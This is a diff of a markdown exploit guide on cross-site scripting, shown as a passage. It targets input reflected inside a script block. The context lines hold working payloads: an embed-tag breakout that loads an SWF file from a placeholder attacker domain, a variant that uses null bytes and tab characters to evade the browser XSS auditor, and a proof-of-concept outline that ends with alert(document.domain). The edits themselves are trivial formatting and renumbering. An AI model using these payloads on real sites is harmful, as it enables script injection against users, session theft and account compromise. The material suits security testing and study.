@@ -45,11 +45,12 @@ User input reflected inside `<script>` block — multiple independent defences (
    ```
 
  Full embed payload:
+
    ```
    ;</script><embed/test='asdf'/sr%00c='//attacker.example.com/xss.swf'/allow%00scriptaccess='always'>
    ```
 
-6. **Evade browser XSS auditor with null-bytes and tab chars (`%09`).**
+1. **Evade browser XSS auditor with null-bytes and tab chars (`%09`).**
 
    ```
    </script><em;<;>;<embed /test=''/+allowscript%00acces%00s='al%00%09ways'+%09%00s%09r%00c='//attacker.example.com/xss2.swf'><em;
@@ -83,6 +84,7 @@ Content-Security-Policy: script-src 'self' https:; object-src https:
 **EXPLOIT** — Chain full sequence; confirm `alert(document.domain)` fires.
 
 **POC:**
+
 ```
 # 1. Host xss.swf: ExternalInterface.call("0);}catch(e){};alert(document.domain);//");
 # 2. Deliver URL with XSS auditor evasion payload
